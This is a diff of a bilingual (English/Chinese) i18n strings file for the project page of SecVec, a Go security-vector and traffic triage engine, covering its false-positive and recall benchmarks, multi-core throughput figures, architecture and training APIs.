-        "inst.l1": "Requires Go 1.22+ with default <code>CGO_ENABLED=1</code> (statically compiles C99 <code>minirehs</code> SIMD/MVS; zero host shared libraries required):",
-        "inst.f1": "All 5 pre-trained full-stack models (Payload / Request / Response / Traffic / Wire) embed in just <code>287.7 KB</code> total.",
-        "inst.l2": "Run full <code>-race</code> unit gates plus the unseen <code>3,554</code>-sample <code>wild_holdout</code> per-genre FPR &amp; 14-family FNR audit:",
-        "inst.f2": "Includes <code>TestBenignRegexAndTextBlockClassificationAndAntiSmuggling</code> (102 admin rule/config/smuggling assertions).",
-        "inst.l3": "Measure 1-core to 16-core QPS, <code>64KB</code> streaming Gbps bandwidth, and <code>0 allocs/op</code> zero-allocation guarantees on your CPU:",
-        "inst.f3": "Zero global mutexes on inference; hot path maintains <code>0 B/op, 0 allocs/op</code>.",
-        "inst.l4": "Deterministically retrain and export all 5 SHA-256 verified <code>assets/*.svmodel</code> files in ~10–25 seconds on pure Go CPU:",
-        "inst.f4": "Fixed PRNG seed <code>Seed=20261207</code> ensures bit-reproducible output.",
-        "fpfn.h2": "False Positive Rate (FPR) &amp; False Negative Rate (FNR) Deep Dive",
-        "fpfn.p": "Evaluated across 5 orthogonal dimensions: Zero-Template-Overlap Holdout (N=649), Unseen Wild Complex Benign Corpus (N=1,845), Unseen Wild Exploits (N=1,709), Admin No-CWE &amp; Anti-Smuggling (N=102), and 31.8K External OOD Triage Calibration.",
-        "fpfn.tab1": "1. Wild Complex Benign FPR (N=1,845)",
-        "fpfn.tab2": "2. 14-Family Recall &amp; FNR (N=1,709)",
-        "fpfn.tab3": "3. Full-Stack 8 Models &amp; Anti-Smuggling",
-        "fpfn.tab4": "4. T4..T1 Triage Tiers (31.8K OOD)",
-        "fpfn.l1": "Strictly hash-isolated <code>1,845</code> real-world complex benign files never seen by the trainer (<code>.min.js</code> bundles, multi-language code, fenced security blogs):",
-        "th.genre": "Complex Benign Genre",
-        "th.count": "Samples",
-        "th.fp": "False Pos",
-        "th.fpr": "Measured FPR",
-        "th.mech": "White-Box Suppression Mechanism &amp; Residual Notes",
-        "fpr.r1": "Full-length quote/bracket balance + <code>suppress_clean_struct</code>; 0 hash-collision FPs",
-        "fpr.r2": "Vowel/UTF-8 prose entropy + URL-decoded clean prose recovery <code>suppress_prose</code>",
-        "fpr.r3": "Cross-segment module syntax consistency <code>SourceCodeCoherence</code> + <code>suppress_source_code</code>",
-        "fpr.r4": "Single-pass Ragel fence gating <code>FencedAttackRatio &ge; 0.80</code> (still catches unfenced needles)",
-        "fpr.r5": "Low inter-segment CV <code>MinifiedJSCoherence</code> (5 residuals are CodeMirror shell lexer fixtures containing literal <code>$(echo ...)</code>)",
-        "fpr.tot": "Total (all wild_holdout benigns)",
-        "fpr.totd": "<strong>Supervised MLP zeroes out opaque N-gram sketches, consuming only 60 white-box + 8 orthogonal grey-box dims</strong>",
-        "fpfn.l2": "<code>1,709</code> unseen wild attacks from <code>SecLists</code>, <code>PayloadsAllTheThings</code>, <code>OWASP CRS</code>, and <code>nuclei-templates</code> CVEs — <strong>92.69% Recall (7.31% FNR)</strong>:",
-        "th.tpfn": "TP / FN",
-        "th.rec": "Threat Recall",
-        "th.fnr": "Miss Rate (FNR)",
-        "th.exact": "Exact Family",
-        "fnr.needle": "5KB~48KB Long-Doc Needle Audit",
-        "fnr.note": "<strong>Honest FN Boundary Disclosure:</strong> The 125 single-packet misses consist primarily of isolated dictionary words (e.g. <code>\"like\"</code> 4B, <code>java.lang.Object</code>, <code>printf(foo)</code>) or pure prose roleplay without override tokens. Forcing single-string alerts on generic words would destroy &lt;0.5% benign FPR; in live traffic, fuzzing bursts are caught within packets by <strong>EdgeGuard sliding-window IP scoring</strong> and <strong>256d WireHighFreqFuzzer</strong>.",
-        "fpfn.l3": "Zero-template-overlap Holdout across all 8 full-stack model tiers (61 classes) plus the 102-sample Admin Rule/Config &amp; Wrapper Anti-Smuggling suite:",
-        "th.model": "Model Tier / Audit Suite",
-        "th.cls": "Classes / N",
-        "fpfn.l4": "4-tier operational alert triage calibrated on <code>31,822</code> external OOD payloads (<code>ROC-AUC = 0.8479</code>) and <code>wild_holdout</code> via <code>pred.TriageTier()</code>:",
-        "th.thresh": "Credibility Floor",
-        "th.oodp": "31.8K External OOD Precision / FDR",
-        "th.act": "Recommended SOC &amp; Gateway Action",
-        "tr.4": "Route to P0 SOC alerts or pair with exact parser/rule policies for blocking",
-        "tr.3": "Primary high-confidence triage queue; contributes high weight to EdgeGuard IP quarantine",
-        "tr.2": "Correlate with HTTP 500/echo response indicators (benign raw SELECT queries land here)",
-        "tr.1": "Mute by default; sample 128B SQ8 digests for offline ClusterAndTag2x discovery",
-        "sc.h2": "Single-Core Latency &amp; Multi-Core Scaling (1 &rarr; 20 Cores Measured)",
-        "sc.p": "Because compiled <code>minirehs.Database</code> automata and <code>*secvec.Model</code> weights are 100% immutable and hot-path buffers live on stack / per-worker pools (<code>0 B/op, 0 allocs/op</code>), concurrency scales near-linearly with zero lock contention or GC pauses.",
-        "sc.c1": "Cores (Apple M1 Ultra · arm64)",
-        "sc.c2": "Short Payload End-to-End QPS",
-        "sc.c3": "64KB Clean .min.js Stream",
-        "sc.c4": "64KB Dense Bomb Top-3 Bailout",
-        "sc.c5": "64KB Sub-Chain Flood Defense",
-        "sc.c6": "Speedup &amp; Heap Allocs",
-        "sc.xeon": "<strong>Dual-Platform Single-Core Reference (ARM64 M1 Ultra vs x86_64 Intel Xeon @ 2.30GHz):</strong> Pure 128d 27-class inference <code>PredictFast2x</code> takes <strong>4.59 µs (~218K QPS/core)</strong> on M1 Ultra and <strong>10.23 µs (~97.8K QPS/core)</strong> on Xeon 2.3GHz; end-to-end embed+predict takes <strong>10.41 µs (~96.0K QPS/core)</strong> on M1 Ultra and <strong>22.60 µs (~44.2K QPS/core)</strong> on Xeon; <code>EdgeGuard</code> quarantined-IP cutoff takes <strong>42.73 ns/op (~23.4M QPS/core)</strong> uncontended (207.2 ns/op under 20-core single-IP contention, &gt;100M QPS across distributed botnet IPs over 64 shards).",
-        "why.h2": "Why Does secvec Reach 10–21 Gbps &amp; 1.35M QPS Without GPUs or ONNX?",
-        "why.p": "Six co-designed systems-engineering optimizations across SIMD prefiltering, bit-parallel automata, L1d cache residency, transposed sparse linear algebra, and zero-allocation stack execution:",
-        "w1.t": "C99 16-Bucket Fat Teddy SIMD + Glushkov MVS",
-        "w1.d": "Enforces <code>&ge;3B</code> literals across all 460+ leaf patterns (<code>NumAlwaysOn == 0</code>). ARM NEON / x86 SSSE3 16-byte vector masks skip 99%+ of bytes at L1 speed while 64-bit Glushkov words advance 64 NFA states per instruction.",
-        "w2.t": "Twin Locationless gateDB (36.9× Anti-Amplification)",
-        "w2.d": "Compiles a twin locationless bitmask DB (<code>ReportLocation=false</code>) alongside <code>prog</code>. Eliminates C-layer <code>cLocs</code> dynamic allocation, sorting, and rescanning on 64KB partial sub-chain complexity bombs.",
-        "w3.t": "Single-Pass 32 KiB L1d Streaming + Top-N Bailout",
-        "w3.d": "Zero-copy <code>SplitSegments</code> streams ~3.5KB chunks inside 32 KiB L1d cache with 512B micro-window 256-bit char-mask dedup, bailing out early once <code>Top-N</code> (default 3) unfenced attack segments saturate.",
-        "w4.t": "256-Byte LUT Lazy Decoding &amp; Zero-CGO Scalar Path",
-        "w4.d": "Single-pass ASCII lowercasing simultaneously checks a 256B escape trigger LUT so 95%+ of unencoded JS/JSON/prose skips 3-pass decoding; pure integers and UUIDs bypass CGO completely.",
-        "w5.t": "Column-Major Transposed Sparse MatMul (Skips ~80% Cols)",
-        "w5.d": "Pre-transposes MLP <code>w1T</code> and prototype <code>protoColT</code> into column-major layout with 16-mask precomputed norms. Because white-box primitives are sparse, <code>if xd == 0</code> skips 75%–85% of columns.",
-        "w6.t": "0 B/op Stack Execution &amp; 64-Shard Lock-Free Concurrency",
-        "w6.d": "<code>PredictFast2x</code> runs entirely on fixed stack arrays (0 heap allocs, 0 GC pressure); <code>EdgeGuard</code> uses 64 shards × 4-way set-associative fixed tables (~320 KB) immune to spoofed-IP OOM.",
-        "tr.h2": "Trainable &amp; Extensible Go APIs (Closed-Loop Pure-Go Evolution)",
-        "tr.p": "No external PyTorch or Python training pipeline required: train from scratch with Hard-Negative Focal Loss, dynamically downgrade/upgrade 64d/128d/256d models, absorb 0-day families in &lt;1 ms, and cluster unknown traffic.",
-        "api.t1": "A. Zero-Alloc Triage + EdgeGuard",
-        "api.t2": "B. Pure-Go Train + Up/Downgrade",
-        "api.t3": "C. <1ms Online 0-Day Incremental",
-        "api.t4": "D. Unsupervised Cluster &amp; Promote",
-        "apith.1": "Capability Domain",
-        "apith.2": "Exported Go Functions / Methods",
-        "apith.3": "Engineering Properties &amp; Use Cases",
-        "apir.1": "Bit-identical 64d / 128d / 256d nested vectors with <code>SensitivityStrict / Balanced / CodeAndDocSafe</code>",
-        "apir.2": "Single-pass L1d streaming scan returning genre coherence, <code>HighDensityBomb</code>, and <code>[ByteStart, ByteEnd)</code>",
-        "apir.3": "<code>0 allocs/op</code> direct CWE &amp; 4-tier <code>TriageTier()</code> verdict with on-demand lazy MITRE ATT&amp;CK enrichment",
-        "apir.4": "Dissects Query/Cookie/Header/JSON parameter locations + Req/Resp/Traffic verdicts + <code>Attacker.Role</code> attribution",
-        "apir.5": "Fixed-memory 64-shard set-associative IP quarantine: first-sight bomb cutoff + cumulative multi-CWE scoring in 42.7 ns",
-        "apir.6": "Intra-tier Fisher weighting + Spherical K-Means++ prototypes + Hard-Negative Focal Loss + Matryoshka prefix reg",
-        "apir.7": "<code>&lt;1 ms</code> training-free 0-day / custom allowlist absorption; Canopy + K-Means++ clustering with 1-call model promotion",
-        "foot.mit": "MIT licensed",
-        "foot.dims": "256d Whitepaper",
-        "foot.fpfn": "FP/FN Report"
-      }
-    };
+(function () {
+  var LANG_KEY = "secvec:lang";
+  var TITLE = {
+    en: "SecVec — Wire-Speed Explainable Matryoshka Security Vectors & Non-Blocking Triage Engine",
+    zh: "SecVec — 线速可解释安全套娃向量、非阻断分诊与边缘防 DDoS 可训练引擎"
+  };
 
-    // Capture original zh HTML on first boot so switching zh <-> en is lossless!
+  var I18N = {
+    en: {},
+    zh: {
+      "skip": "跳转至正文",
+      "nav.arch": "套娃架构", "nav.fpr": "误报率审计", "nav.recall": "检出与分诊",
+      "nav.scale": "1→20核扩展", "nav.fast": "极速原理", "nav.bound": "能力边界",
+      "nav.usage": "可训练接口", "nav.report": "误报/漏报报告 ↗",
+      "toc.title": "目录大纲",
+      "toc.0": "摘要与核心指标", "toc.1": "三层套娃架构", "toc.2": "Holdout 与野生误报率",
+      "toc.3": "14 家族检出与分诊", "toc.4": "1→20 核并发扩展", "toc.5": "高性能原理与防 DDoS",
+      "toc.6": "非阻断定位与诚实边界", "toc.7": "安装与可训练 Go API", "toc.8": "实验复现与 BibTeX",
+      "rail.title": "实测验证快照", "rail.ver": "当前版本", "rail.mod": "内置 5 模型总计",
+      "rail.hfpr": "Holdout 误报率", "rail.wfpr": "野生集误报率", "rail.rec": "野生威胁检出率",
+      "rail.qps": "16 核零分配吞吐", "rail.bw": "64KB 流式带宽", "rail.ddos": "DDoS 隔离短路",
+      "hero.kicker": "系统工程专论 · TEDDY SIMD + GLUSHKOV 位并行 MVS · MIT 开源制品",
+      "hero.deck": "线速可解释安全套娃向量、非阻断告警分诊与可训练边缘防 DDoS 引擎",
+      "hero.sub": "零 GPU、零 ONNX、零 Python 的单二进制 Go 安全向量化与轻量分类引擎：将任意长度 L7 载荷、64KB+ 前端混淆代码/技术长文、HTTP 双向交互及 L4/TLS 会话流编码进前缀比特恒等的 <code>PVec(64) ⊂ PVec2x(128) ⊂ PVec4x(256)</code> 套娃空间——经 3,554 条未见野生真实样本、31,822 条外部 OOD 流量与 20 核零分配基准验证。",
+      "meta.origin.k": "作者与技术血统", "meta.corpus.k": "盲测验证语料规模",
+      "meta.corpus.v": "1,733 Holdout · 3,554 野生盲测 · 31.8K OOD",
+      "meta.runtime.k": "运行时资源占用", "meta.runtime.v": "无 GPU/ONNX · 5 模型共 287.7 KB · 0 堆分配",
+      "meta.space.k": "套娃嵌套向量空间",
+      "cta.install": "安装 Go 模块", "cta.bench": "图表与实测数据 ↓",
+      "cta.github": "GitHub 仓库 ↗", "cta.cite": "引用 BibTeX",
+      "ga.head": "图形摘要 · 套娃协议栈",
+      "ga.in.t": "多源流量与长文输入", "ga.core.t": "Teddy + MVS + 稀疏 MLP",
+      "ga.b1": "野生复杂负例特异度（0.38% 误报 · Holdout 0.00% 误报）",
+      "ga.b2": "未见真实攻击总检出率（14 家族 · 32/32 反外壳夹带）",
+      "ga.b3": "5–48KB 超长文档非围栏夹带字节偏移精准定位率",
+      "ga.b4": "16–20 核零分配线性扩展（135.2 万 QPS · 21.85 Gbps）",
+      "ga.footL": "<b>单核 10.41 µs · DDoS 短路 42.7 ns</b> · 0 <code>allocs/op</code>",
+      "kpi.1.t": "标准集 / 野生复杂集误报率",
+      "kpi.1.s": "Holdout <strong>0/370</strong> · 野生集 <strong>7/1,845</strong>（含 <code>.min.js</code>/源码/技术博客）· <strong>70/70</strong> 规则与日志 0 误报",
+      "kpi.2.t": "未见真实威胁检出率",
+      "kpi.2.s": "1,584/1,709 未见真实攻击（漏报率 7.31%）· <strong>32/32</strong> 反外壳夹带 · <strong>97.0%</strong> 长文字节定位",
+      "kpi.3.t": "16 核零分配并发吞吐",
+      "kpi.3.s": "单核 <strong>10.41 µs</strong>（9.6 万 QPS）→ 16 核 <strong>14.11×</strong> 线性提速 · 热路径 <strong>0 B/op, 0 allocs/op</strong>",
+      "kpi.4.t": "64KB 流式带宽 & DDoS 短路",
+      "kpi.4.s": "干净 <code>.min.js</code> <strong>11.20 Gbps</strong> · 封禁 IP 短路 <strong>42.7 ns</strong> · <strong>&lt;1 ms</strong> 在线增量学习",
+      "abs.label": "摘要（Abstract）",
+      "abs.text": "在 WAF、NDR 旁路探针与 MITM 流量审计管线中直接运行 MiniLM/BERT/ONNX 文本嵌入，普遍面临毫秒级推理高延迟、黑盒维度不可解释、<code>1024B</code> 头部截断盲区，以及在前端混淆 <code>.min.js</code>、多语言源码、安全技术博客与管理面 WAF 规则上大面积误报的工程困境。<strong>SecVec v0.2.4</strong> 基于 <a href='https://github.com/yaklang/minirehs' target='_blank' rel='noopener noreferrer'><code>minirehs</code></a>（C99 16 桶 Fat Teddy SIMD 向量预过滤 + Glushkov 位并行 <code>BackendMVS</code> + 纯 Go <code>minirehs/ragel</code> 算子链组合子）构建了面向安全语义的非阻断向量化与可训练分诊引擎。通过严格层内独立归一化（<code>TierUnitInto</code>），SecVec 将任意长度 L7 载荷、HTTP 双向交互与 L4/TLS/NDR 会话遥测统一编码进满足前缀比特恒等的<strong>三层套娃向量空间</strong>（<code>PVec(64) ⊂ PVec2x(128) ⊂ PVec4x(256)</code>，<code>p4x.To2x() == p2x</code>），并由总重仅 <strong>287.7 KB</strong> 的列主序转置稀疏混合 MLP + 多原型模型完成 61 类细粒度判别。在严格零模板重叠 Holdout（<code>N = 1,733</code>）与完全未接触训练器的 <code>wild_holdout</code> 真实语料（<code>N = 3,554</code>）上，SecVec 实现 Holdout <strong>0.00%</strong> 误报率、野生复杂业务语料 <strong>0.38%</strong> 误报率（<code>7 / 1,845</code>）、70 条管理面正则/配置日志 <strong>0 自锁误报</strong>及 <strong>32 / 32（100%）</strong>规则外壳反夹带拦截、未见攻击 <strong>92.69%</strong> 检出率与 5–48KB 长文 <strong>97.00%</strong> 字节区间定位率；单核端到端耗时仅 <strong>10.41 µs/op</strong>，16–20 核全程<strong>零堆分配</strong>线性扩展至 <strong>135.2 万 QPS</strong> 与 <strong>11.20–21.85 Gbps</strong>，对已隔离 DDoS 攻击源单核短路仅需 <strong>42.7 ns/op</strong>。",
+      "s1.k": "第 1 节 · 系统架构与三层套娃向量空间",
+      "s1.h2": "单遍 SIMD + 位并行提取管线与前缀比特恒等子空间",
+      "s1.p": "每个 64 维层块（<code>[0..63]</code>、<code>[64..127]</code>、<code>[128..255]</code>）在层内独立执行单位化定标（<code>TierUnitInto</code>），严禁跨层混除单一全局模长，从数学上保证 <code>p4x.To2x() == p2x</code> 与 <code>p2x.ToPVec() == pvec</code> 100% 比特级恒等，支持边缘与中心节点免重训自由升降维。",
+      "f1.title": "端到端线速套娃安全向量管线与四维防过拟合验证协议",
+      "f1.cap": "<strong>图 1 | 套娃安全向量架构与四维验证体系。</strong> <strong>a</strong>，多层流量接入管线：L7 参数、64KB+ 代码/长文、HTTP 双向报文与 L4/TLS 会话流经 32 KiB L1d 缓存常驻语法分段器与单遍 <code>minirehs/ragel</code> 自动机（16 桶 Fat Teddy SIMD + 无位置门控库 <code>gateDB</code> + Glushkov 位并行 MVS），映射为 64/128/256 维嵌套向量，由列主序稀疏混合 MLP/原型头与 <code>EdgeGuard</code> 组相联表完成分诊与防 DDoS 隔离。 <strong>b</strong>，覆盖零模板泄漏 Holdout、野生复杂正负盲测集、3.18 万条外部 OOD 流与 1→20 核无锁扩展的四维验证协议。",
+      "spec.t1": "样本对照 A · 64KB .min.js 压缩包 vs 混淆 DOM XSS",
+      "spec.t2": "样本对照 B · 管理面 WAF 规则下发 vs 规则外壳夹带绕过",
+      "spec.t3": "样本对照 C · 32KB 技术博客围栏 PoC vs 尾部非围栏盲注",
+      "spec.a.lead": "为什么传统关键词/高熵分类器在前端流量上误报炸锅：Webpack <code>.min.js</code> 充满高密括号、<code>Function(</code> 与 <code>innerHTML</code>，必须依靠白盒体裁抑制器（<code>[76..81]</code>）与语法算子转移矩阵联合消歧。",
+      "spec.b.lead": "安全管控面常通过 HTTP 接口下发含真实攻击字面量的 Suricata、ModSecurity <code>SecRule</code> 与 YARA 规则。SecVec 将合法规则映射至无 CWE 的 <code>BenignRegexRule</code>，同时以引号感知括号深度封堵提前闭合外壳夹带（<code>32/32</code> 全部拦截）。",
+      "spec.c.lead": "不同于在 <code>1024B</code> 处截断的 BERT/ONNX 模型，<code>AnalyzeDocumentTopN</code> 以 3.5KB L1d 分片流式全扫 48KB 长文，在抑制 Markdown <code>```</code> 围栏教学代码的同时，将中后段非围栏真攻击精确定位至字节区间。",
+      "feat.1.t": "L7 核心形态与 16 大攻击链",
+      "feat.1.d": "40 维白盒特征（字节形态熵、括号引号对称度、懒解码深度、16 大攻击家族 Ragel 链推进深度）+ 8 维 Paley Hadamard 语法转移谱 + 16 维 3/4-gram 指纹。",
+      "feat.2.t": "良性体裁抑制器与 HTTP 双向层",
+      "feat.2.d": "24 维漏洞子原语与 6 维高精度良性抑制器（<code>.min.js</code>、Markdown 围栏、散文、正则/配置日志）+ 40 维 HTTP 双向交互特征（参数位置、敏感路径、报错/<code>uid=</code> 回显耦合）。",
+      "feat.3.t": "L4 传输/TLS 指纹与 NDR 高频源",
+      "feat.3.d": "64 维传输与会话时序特征（TCP 微小分片绕过、慢速连接、JA3/SNI DGA 熵、C2 心跳周期抖动、DNS 隧道、高频模糊爆破源锁定）+ 64 维宽幅跳字全息 Sketch。",
+      "tbl7.sum": "表 1 · 256 维套娃安全向量可解释性与底层数学规范全表（[0..255]）",
+      "tbl7.note": "<code>dims.go</code> 中全部 256 个维度的算法定义均由 CI 单测 <code>TestDimensionDocSync</code> 强制与 <a href='https://github.com/yaklang/secvec/blob/main/docs/DIMENSIONS.md' target='_blank' rel='noopener noreferrer'><code>docs/DIMENSIONS.md</code></a> 逐维对齐校验，前缀比特恒等由 <code>TestMatryoshkaPrefixIdentityAndSQ8</code> 锁定。",
+      "th.tier": "套娃层级", "th.range": "维度区间", "th.kind": "可解释性分级", "th.alg": "物理含义与算子提取算法",
+      "s2.k": "第 2 节 · 误报率（FPR）全量盲测与管理面反夹带审计",
+      "s2.h2": "零模板重叠 Holdout（0.00% 误报）与真实复杂业务语料盲测（0.38% 误报）",
+      "s2.p": "安全检测引擎落地的头号天敌是在正常研发代码、前端构建产物、技术文章与运维规则上产生海量误报。我们在按种子哈希严格隔离的零重叠 Holdout（<code>idx % 4 == 3</code>）与完全未接触训练器的 1,845 条真实复杂文件 + 102 条规则/配置/红队反夹带样本上进行了逐体裁审计。",
+      "f2.title": "全栈 8 模型 Holdout Macro-F1 与野生复杂负样本逐体裁特异度（100% − FPR）",
+      "leg.m128": "128d 默认载荷模型 (Macro-F1 98.77% · 82 KB)",
+      "leg.zeroFp": "0.00% 误报体裁 & 256d 全栈模型 (F1 99.55%)",
+      "leg.http": "HTTP 请求/响应/交互模型 (100% F1) & 源码/博客 (<0.3% FPR)",
+      "leg.minjs": "前端混淆压缩包 .min.js (0.92% FPR · 5/545)",
+      "f2.cap": "<strong>图 2 | 多模型 Holdout 精度与真实复杂业务负样本误报审计。</strong> <strong>a</strong>，全栈 8 个维度模型（共 61 类）在零模板重叠 Holdout 上全部达成 <strong>0.00%</strong> 正常误报率与难负例误报率；128d 模型免重训直接裁剪为 64d（<code>Downgrade(64)</code>）仍保持 97.80% Macro-F1。 <strong>b</strong>，1,845 条未见真实复杂负样本与 70 条管理面正则/运维日志的特异度分布：总体野生误报率仅 <strong>0.38%</strong>，管理面规则 0 CWE 污染，32 条外壳夹带对抗样本 <strong>100%（32/32）</strong>检出。",
+      "tbl2.sum": "表 2 · 野生复杂业务负样本分体裁误报率（N = 1,845）与管理面反外壳夹带审计（N = 102）",
+      "tbl1.sum": "表 3 · 全栈 8 个维度模型零模板重叠 Holdout 评测总表（61 类分类体系，内置 5 模型共 287.7 KB）",
+      "th.genre": "业务语料体裁 / 对抗测试集", "th.samples": "样本数", "th.anchor": "归入目标分类", "th.notes": "流量特征与消误报 / 反夹带验证结果",
+      "th.model": "评测模型与维度层级", "th.cls": "分类数", "th.size": "模型体积",
+      "s3.k": "第 3 节 · 未见攻击检出率、漏报根因拆解与四级告警分诊",
+      "s3.h2": "14 大家族真实攻击检出率（92.69%）、单包漏报边界与 3.18 万 OOD 分诊校准",
+      "s3.p": "测试集直接抽取自 OWASP CRS 回归集、Nuclei 真实 CVE 模板、PayloadsAllTheThings 与 SecLists（与训练生成器零重叠，共 1,709 条真实攻击），并叠加 200 篇 5–48KB 非围栏长文夹带样本与 31,822 条外部大规模 OOD 混合流。",
+      "f3.title": "14 大攻击家族野生检出率 / 漏报率分布与四级非阻断可信分诊漏斗",
+      "flt.all14": "全部 14 个家族", "flt.core": "主力高检出 ≥90% (7)", "flt.tail": "长尾边界家族 (7)",
+      "leg.rec95": "检出率 ≥ 95% (JNDI, CRLF, 路径穿越, SSTI, SSRF, XSS)",
+      "leg.recMid": "检出率 44.8–91.3% (开放重定向, WebShell, NoSQLi, SQLi, XXE, CMDi, 反序列化, Prompt)",
+      "leg.fnr": "单包漏报尾巴 (总计 7.31% · 高频爆破由 EdgeGuard 会话层锁定)",
+      "f3.cap": "<strong>图 3 | 未见真实威胁检出率与生产四级分诊水位校准。</strong> <strong>a</strong>，<code>wild_holdout</code> 1,709 条未见攻击逐家族检出率（总体 <strong>92.69%</strong>，漏报率 <strong>7.31%</strong>；悬停任意行查看 CWE/ATT&amp;CK 编号及未报样本精确根因）。 <strong>b</strong>，31,822 条外部 OOD 混合流量四级分诊表现（<code>T4_Critical</code> 精确率达 <strong>99.94%</strong> / 误报占比仅 0.06%；<code>T3+T4</code> 直接滤除 84.25% 外部灰区噪声）以及 5–48KB 长文非围栏夹带 <strong>97.00%</strong> 字节区间定位率。",
+      "fn1.t": "为什么不把剩余 125 条漏报短词强行塞进正样本过拟合？",
+      "fn1.p": "对全部 125 条单包漏报逐条白盒拆解显示：其中 34 条为无语法上下文的纯字典词或基础 JDK 类名（如 <code>\"like\"</code>、<code>java.lang.Object</code>、<code>strip_tags()</code>），18 条为无覆盖指令的纯散文故事角色扮演，14 条为 <code>&le;7B</code> 单字符微探针。若在单字符串层强判通用短词为攻击，将直接摧毁正常搜索与 Java/PHP 业务 <strong>&lt;0.5% 的低误报底线</strong>；实战中字典爆破必伴随同 IP 高频变异，由 <code>EdgeGuard</code> 滑窗与 <code>256d WireHighFreqFuzzer</code> 秒级锁定。",
+      "fn2.t": "彻底消灭 1024B 头部填充截断盲区",
+      "fn2.p": "攻击者常在请求体头部填充 8–32KB 正常 JSON 或文章以绕过 ONNX/Transformer 模型的 512 Token 截断窗口。<code>AnalyzeDocumentTopN</code> 以单遍 L1d 分片配合 256-bit <code>floodCharMask</code> 强制尾窗检查，在 48KB 长文中实现 <strong>96.0%</strong> 威胁检出与 <strong>97.0%（194/200）</strong>精确 <code>[ByteStart, ByteEnd)</code> 字节区间归因。",
+      "tbl4.sum": "表 4 · 生产网关与 SOC 四级可信分诊消费指南（基于 31,822 条外部 OOD 与 3,554 条 wild_holdout 校准）",
+      "tbl3.sum": "表 5 · 14 大真实攻击家族检出率（Recall）、漏报率（FNR）与白盒边界台账（N = 1,709 + 200 长文）",
+      "th.gate": "校准可信度门槛", "th.policy": "生产网关与 SOC 消费策略建议",
+      "th.fam": "攻击家族标签", "th.fnroot": "检出覆盖亮点与剩余单包漏报边界说明",
+      "s4.k": "第 4 节 · 单核延迟与 1 → 20 核无锁并发扩展基准",
+      "s4.h2": "单核 10.4 µs 端到端推理与 1 → 20 核线性扩展（135.2 万 QPS / 21.85 Gbps）",
+      "s4.p": "由于编译后的 <code>minirehs.Database</code> 自动机与加载后的 <code>*secvec.Model</code> 权重均为 100% 不可变只读结构，且每协程特征提取与推理全程运行在固定栈数组上（<strong>0 B/op, 0 allocs/op</strong>），多核并发无任何互斥锁、无缓存行伪共享、无 GC 停顿抖动。",
+      "f4.title": "1 → 20 核并发吞吐扩展曲线（Apple M1 Ultra）与双架构单核延迟阶梯",
+      "flt.qps": "短载荷 QPS 扩展 (0 分配)", "flt.gbps": "64KB 流式线速带宽 (Gbps)",
+      "leg.scCrimson": "端到端推理 QPS (135.2 万) / 64KB 高密炸弹 Top-3 (21.85 Gbps)",
+      "leg.scTeal": "零堆分配热路径操作 (0 B/op) & 干净 64KB .min.js (11.20 Gbps)",
+      "leg.scBlue": "全量白盒解释 / HTTP 全流拆解 / 64KB 子链洪泛 (11.04 Gbps)",
+      "f4.cap": "<strong>图 4 | 多核线性扩展与单核操作延迟阶梯。</strong> <strong>a</strong>，在 Apple M1 Ultra（16 性能核 + 4 能效核，<code>CGO_ENABLED=1</code>，<code>-cpu=1,2,4,8,16,20</code>）实测：128d 向量化 + 27 类分类在 16P 核上达 <strong>1,352,082 QPS</strong>（<strong>14.11×</strong> 加速，均摊 739.6 ns，0 分配）；64KB 流式全扫在干净 <code>.min.js</code> 上达 <strong>11.20 Gbps</strong>（15.54×），在高密炸弹早退下达 <strong>21.85 Gbps</strong>（15.39×）。 <strong>b</strong>，对数坐标单核延迟阶梯（42.73 ns 至 727.6 µs），悬停可对比 Intel Xeon 2.30GHz 云主机单核数据。",
+      "tbl5.sum": "表 6 · 1 → 2 → 4 → 8 → 16 → 20 核并发扩展实测矩阵（Apple M1 Ultra · 全程 0 GC 抖动）",
+      "tbl6.sum": "表 7 · Apple M1 Ultra (arm64) vs Intel Xeon 2.3GHz (x86_64) 单核延迟与内存分配台账",
+      "th.spd": "多核加速比", "th.bench": "基准测试项",
+      "s5.k": "第 5 节 · 高性能底层工程原理与边缘防 DDoS 自愈",
+      "s5.h2": "为什么性能这么高？六大硬件亲和设计与 EdgeGuard 高密炸弹隔离",
+      "s5.p": "SecVec 绝非“用 Go 包了一层正则循环”——其亚十微秒级延迟与对复杂度炸弹的天然免疫力，源自 SIMD 向量预过滤、双生无位置位并行自动机、L1d 缓存常驻分段、列主序稀疏矩阵乘与固定内存分片隔离的协同设计。",
+      "f5.title": "底层算法消融对比（双生 gateDB 与稀疏矩阵乘）及 EdgeGuard 防 DDoS 隔离生命周期",
+      "f5.cap": "<strong>图 5 | 算法复杂度防御消融与 EdgeGuard 秒级熔断机制。</strong> <strong>a</strong>，同源编译无位置报告的位并行门控库 <code>gateDB</code> 彻底消除 64KB 子链洪泛下的 C 层 <code>cLocs</code> 扩容排序爆炸（单核提速 <strong>36.9×</strong>）；<code>Top-3</code> 饱和早退将 64KB 炸弹耗时减半（<strong>2.02×</strong>）；列主序转置矩阵（<code>w1T</code>/<code>protoColT</code>）直接跳过 75–85% 零值特征列。 <strong>b</strong>，首包检出 64KB <code>HighDensityBomb</code> 或跨 CWE 滑窗超限后，<code>EdgeGuard</code> 在固定 ~320 KB 组相联表（64 分片 × 64 桶 × 4 路）内即刻封禁源 IP，后续洪泛包单核短路仅 <strong>42.73 ns/op</strong>（20 核同时敲击同一热点 IP 为 <strong>207.2 ns/op</strong>，分布式多源僵尸网络整机短路能力 <strong>&gt;1 亿 QPS</strong>）。",
+      "p1.t": "16 桶 Fat Teddy (NumAlwaysOn=0)",
+      "p1.d": "启动时硬校验全部 460+ 条叶子模式均含 ≥3B 字面量锚点（否则直接拒绝启动），利用 NEON/SSSE3 寄存器以 L1 带宽跳过 99%+ 无关字节，再以 Glushkov MVS 单指令并行推进 64 个状态。",
+      "p2.t": "双生 gateDB 36.9× 抗子链洪泛",
+      "p2.d": "与主定位程序同源编译无位置门控库 <code>gateDB</code>（<code>WithReportLocation(false)</code>），面对重复数千次半截攻击词元的 64KB 炸弹仅做 O(N) 位掩码判定，彻底消灭位置数组爆炸。",
+      "p3.t": "32 KiB L1d 分片与 Top-N 早退",
+      "p3.d": "零拷贝 <code>SplitSegments</code> 按 ~3.5KB 粒度常驻单核 L1d 缓存，配合 256-bit <code>floodCharMask</code> 饱和去重与强制尾窗检查，集满 Top-N 异常段即刻标记炸弹并早退。",
+      "p4.t": "256B 单遍查表懒解码与零 CGO 标量",
